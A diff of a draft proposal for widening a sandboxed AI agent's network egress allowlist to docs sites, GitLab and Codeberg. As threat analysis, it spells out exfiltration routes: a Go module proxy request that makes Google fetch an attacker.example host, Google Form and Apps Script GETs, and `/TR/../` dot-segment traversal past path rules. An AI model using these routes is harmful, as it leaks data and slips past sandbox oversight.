@@ -1,14 +1,15 @@
 # Egress: docs sites, forges and WebFetch
 
-A proposal, drafted 2026-11-15 and not yet agreed. Nothing here is built. It widens the egress allowlist so the agent can read current documentation from trusted sites, and read GitLab and Codeberg as it reads GitHub, all read-only. It also looks at turning on Claude Code's WebFetch tool, which decides how useful the docs hosts are. The open questions are near the end.
+A proposal, drafted 2026-11-15 and not yet agreed. Nothing here is built. It widens the example egress allowlist so the agent can read current documentation from trusted sites, and read GitLab and Codeberg as it reads GitHub, all read-only. Each user can already add any of these hosts to their own allowlist; the plan covers what the example offers, and the proxy changes some hosts need first. It also looks at turning on Claude Code's WebFetch tool, which decides how useful the docs hosts are. The open questions are near the end.
 
 ## Where things stand
 
-- The allowlist, a YAML file each user copies from `egress/allowlists/allowlist.example.yaml`, names hosts exactly, and each rule gives methods and a path pattern for the hosts it lists. The proxy's certificate names each host too. A bare domain such as `google.com` covers only that exact name, and there are no wildcards.
+- Each user's allowlist is a YAML file, copied from `egress/allowlists/allowlist.example.yaml` and read when the proxy starts. Each rule lists hosts, methods and a path pattern that must match the whole request target (`egress/README.md`, "Allowlist"). A host is an exact lowercase name, so a bare domain such as `google.com` covers only that name, and the schema refuses wildcards. The proxy's certificate names each host too.
+- A change to the example reaches no one's proxy by itself: each user copies the new rules into their own `allowlist.yaml` and restarts the proxy.
 - The threat model's test (`egress/README.md`) is whether an attacker can read what is sent to a destination. On a docs site its owner runs, only the owner reads the logs, so a `GET` there passes. The exceptions are hosts that fetch a URL named in a request, and hosts that show their users who read their content, such as download counts. `egress/README.md` already lists the second as a slow leak.
-- PyPI, `nodejs.org` and `codeload.github.com` wait until something needs them (`egress/README.md`, "Allowlist").
+- The example allows npm installs and reads from public GitHub repos. PyPI, `nodejs.org` and `codeload.github.com` stay out of it until something needs them (`egress/README.md`, "Allowlist").
 - Credential headers are removed from every request. The list is `egress/src/policy/credentialHeaders.ts`: `authorization`, `proxy-authorization`, `cookie` and `x-api-key`.
-- The agent learns what it can reach from `agent/claude-sandbox.example/rules/sandbox.md`, which says docs sites are unreachable.
+- The agent learns what it can reach from `~/.claude-sandbox/rules/sandbox.md`, which each user keeps in step with their allowlist. The sample, `agent/claude-sandbox.example/rules/sandbox.md`, matches the example and says docs sites are unreachable.
 - WebFetch is left out of the sandbox's tools on purpose: `agent/claude-local.sh` passes `--tools "Bash,Read,Edit,Write"`, and its comment gives the reasons, "open internet, and its domain check goes to Anthropic".
 
 ## What was checked
@@ -34,15 +35,16 @@ The model's context is 131,072 tokens (`CLAUDE_CODE_MAX_CONTEXT_TOKENS`), so a `
 
 ## Findings
 
-1. **Hosts must be exact names.** The draft's `://` rows each become the docs host they meant (tables below). A wildcard would be a hole, not a shortcut: under `google.com`, a `GET` to a Google Form's `formResponse` URL submits the form, and `script.google.com` runs anyone's Apps Script on a `GET`. Either delivers data straight to an attacker.
-2. **Some hosts fetch what a `GET` names.** `proxy.golang.org` fetches an unknown module from wherever its path points: `GET https://proxy.golang.org/attacker.example/<data>/@v/list` makes Google request `https://attacker.example/<data>?go-get=1`. A lookup on `sum.golang.org` of a module it hasn't seen makes it fetch the module too. Both are open channels out, so they stay off whatever methods are allowed. `www.w3.org` has historically run services that fetch a URL from a query string, such as its online XSLT and RDF validator. I didn't check which still run; a `/TR/` path rule makes that moot. `validator.w3.org` and `jigsaw.w3.org` fetch URLs by design and stay off.
+1. **Hosts must be exact names.** The draft's `://` rows each become the docs host they meant (tables below). A wildcard would be a hole, not a shortcut, and the schema refuses one: under `google.com`, a `GET` to a Google Form's `formResponse` URL submits the form, and `script.google.com` runs anyone's Apps Script on a `GET`. Either delivers data straight to an attacker.
+2. **Some hosts fetch what a `GET` names.** `proxy.golang.org` fetches an unknown module from wherever its path points: `GET https://proxy.golang.org/attacker.example/<data>/@v/list` makes Google request `https://attacker.example/<data>?go-get=1`. A lookup on `sum.golang.org` of a module it hasn't seen makes it fetch the module too. Both are open channels out, so they stay off whatever methods are allowed. `www.w3.org` has historically run services that fetch a URL from a query string, such as its online XSLT and RDF validator. I didn't check which still run; a `/TR/` path rule keeps them out only with a guard against dot segments (finding 6). `validator.w3.org` and `jigsaw.w3.org` fetch URLs by design and stay off.
 3. **The registries need tools the image doesn't have.** The image has `npm`, `pnpm` and `python3`, but no `pip`, `uv`, `cargo`, `go`, `dotnet`, `mvn`, `gradle` or `gem`. Each runtime also needs its own setting to trust the proxy's CA, and Cargo, Go and Java are untested (`egress/README.md`, "Why it terminates TLS"). Some need hosts beyond the draft's, as NuGet does.
 4. **Without WebFetch, docs pages are too big to read.** `curl` gives the agent raw HTML (table above). The sources on GitHub are smaller and reachable today, but `sandbox.md` doesn't say so. WebFetch would convert pages and keep them out of the agent's context ("WebFetch").
 5. **GitLab and Codeberg serve everything from one host.** Clone, raw files and the API share `gitlab.com` or `codeberg.org`, so GitHub's split by host becomes path rules on one host. Both also take tokens that the credential list misses ("GitLab and Codeberg").
+6. **Path rules need a guard against dot segments.** The proxy sends the request target as the client wrote it, and a server that normalizes `/TR/../<anything>` serves `/<anything>`. So `/TR/.*` would allow all of `www.w3.org`, and `/api/v4/.*` all of `gitlab.com`. The example's `github.com` rules are safe, since an owner can't start with a dot. Every new path rule needs the guard on each segment, including `%2e`, which some servers decode first, unless the proxy refuses dot segments for every host (open question 6).
 
 ## Proposed hosts
 
-"Draft" is the CSV this plan started from. Unless a row says otherwise, a host's rule is `GET` and `HEAD` of any path, the rule `registry.npmjs.org` has.
+"Draft" is the CSV this plan started from. Unless a row says otherwise, a host gets `GET` and `HEAD` of any path, as `registry.npmjs.org` has in the example.
 
 ### Documentation
 
@@ -102,7 +104,7 @@ A registry's owners can see download counts per file, the slow leak `egress/READ
 
 ## GitLab and Codeberg
 
-Each of GitHub's three rules becomes a path rule on the one host:
+What the example allows on each GitHub host becomes path rules on the one host:
 
 | GitHub rule                                | `gitlab.com`                                                                                                                                 | `codeberg.org`                                                    |
 | ------------------------------------------ | -------------------------------------------------------------------------------------------------------------------------------------------- | ----------------------------------------------------------------- |
@@ -112,7 +114,7 @@ Each of GitHub's three rules becomes a path rule on the one host:
 
 GitLab's clone pattern takes any depth of groups, and the form without `.git` may go too, since git follows the redirect. Two things GitHub's rules don't need:
 
-- **Dot segments.** On `github.com`, an owner can't start with a dot, so `..` can't shorten the path. GitLab's and Codeberg's patterns need the same guard on every segment. Otherwise `/api/v4/../../<anything>` reaches any page on the host once the server normalizes it.
+- **Dot segments.** On `github.com`, an owner can't start with a dot, so `..` can't shorten the path. GitLab's and Codeberg's patterns need a guard on every segment, unless the proxy refuses dot segments itself (finding 6).
 - **Tokens the credential list misses.** GitLab takes a token in a `PRIVATE-TOKEN` header (and a CI token in `JOB-TOKEN`), or in a `private_token` query parameter. I believe Forgejo, which Codeberg runs, still takes `token` and `access_token` query parameters. A token found in a project could then make authenticated reads of its owner's private repos, which breaks Security principle 8. The proposal: add `private-token` and `job-token` to `credentialHeaders.ts`, which also redacts them in the logs, and refuse a request whose query names a token (open question 6).
 
 Fetch counts are visible to a GitLab project's members, the same slow leak as GitHub's clone counts.
@@ -273,14 +275,15 @@ Compared with this plan's documentation and CVE hosts:
 3. **WebFetch.** Turn it on, which revisits the choice in `claude-local.sh`? If so, with the docs hosts or after them?
 4. **Docs sources.** Tell the agent in `sandbox.md` now that many docs' sources are on GitHub, through `raw.githubusercontent.com`, with no new hosts? A source on `main` may run ahead of the released version.
 5. **W3C scope.** `/TR/` only, or more of `www.w3.org`? HTML, DOM, Fetch and URL live on `*.spec.whatwg.org`, if those are wanted.
-6. **Forge tokens.** Add `private-token` and `job-token` to `credentialHeaders.ts`? Refuse token query parameters in the path patterns, or as a separate check in `requestRefusalReason`?
+6. **Checks in code or in patterns.** Add `private-token` and `job-token` to `credentialHeaders.ts`? Refuse token query parameters and dot segments in the example's path patterns, or as checks in `requestRefusalReason`? A pattern protects only the users who copy it, and anyone writing their own must get it right; a check in code holds whatever a user's allowlist says.
 7. **`sandbox.md` length.** List each host on its own line, or group the docs hosts on one? The file is in every session's prompt.
 8. **This repo's stack.** Add docs hosts for what the repo itself uses, such as `fastify.dev` and `pnpm.io`?
+9. **The example's scope.** Put every agreed host in the example, and `sandbox.md` to match, or keep the example small and leave these tables as the list each user picks from?
 
 ## Proposed order
 
-1. **Docs and CVE hosts.** `allowlist.example.yaml`, with one shared rule for the hosts that allow `GET` and `HEAD` of any path, and `www.w3.org`'s `/TR/` rule. Then `exampleAllowlist.mock.ts` and the tests, `egress/README.md`'s "Allowlist" section, and `sandbox.md`.
-2. **GitLab and Codeberg,** with the credential and query changes and their tests.
+1. **Docs and CVE hosts.** In `allowlist.example.yaml`, one rule listing the hosts that allow `GET` and `HEAD` of any path, and one for `www.w3.org`'s `/TR/` paths, guarded against dot segments in the pattern or in code (open question 6). Then `exampleAllowlist.mock.ts`, which a test keeps equal to the example, `egress/README.md`'s "Allowlist" table, and `sandbox.md`. Without a code check, this step changes no proxy code.
+2. **GitLab and Codeberg,** their rules in the example, with the credential, query and dot-segment changes and their tests.
 3. **WebFetch,** if chosen.
 4. **Registries,** each when a tool for it is in the image, with a discovery run.
 
@@ -288,7 +291,7 @@ Compared with this plan's documentation and CVE hosts:
 
 - From the repo root, for each step: `pnpm check && pnpm lint && pnpm format:check && pnpm test && pnpm --filter ltd-egress test:integration`.
 - `sandbox.md`, `claude-local.sh` and the managed settings are in `agent/`, which has no automated checks: run the Verify sections of `egress/README.md` and `agent/README.md` (`CLAUDE.md`).
-- **After step 1,** in a session: a page on each new host answers `200`; a `POST` to one gets `403` and `method or path not allowed`; `https://www.w3.org/` outside `/TR/` gets `403`.
+- **After step 1,** copy the new rules into your own `allowlist.yaml` and `sandbox.md` into `~/.claude-sandbox/rules/`, and run `docker compose restart egress`. Then in a session: a page on each new host answers `200`; a `POST` to one gets `403` and `method or path not allowed`; `https://www.w3.org/` outside `/TR/` gets `403`, and so does `/TR/../` sent with `curl --path-as-is`.
 - **`pkg.go.dev`:** if you have a domain whose server logs you can read, `GET https://pkg.go.dev/<your-domain>/x` and expect no request to your server. I believe an unknown module only gets a page with a "Request" button that sends a `POST`.
 - **After step 2:** `git ls-remote` of `https://gitlab.com/gitlab-org/gitlab-foss`, of a project in a nested group, and of `https://codeberg.org/forgejo/forgejo`; a raw file and an API read on each; `git push` refused; a path with `..` refused; a `PRIVATE-TOKEN` header redacted in the record and absent from what reached the site; a `private_token` query refused.
 - **After step 3:** WebFetch of a listed docs page answers; one of an unlisted host fails, and the agent writes an `Egress blocked:` line; the prompt size from `agent/README.md`'s check 6.
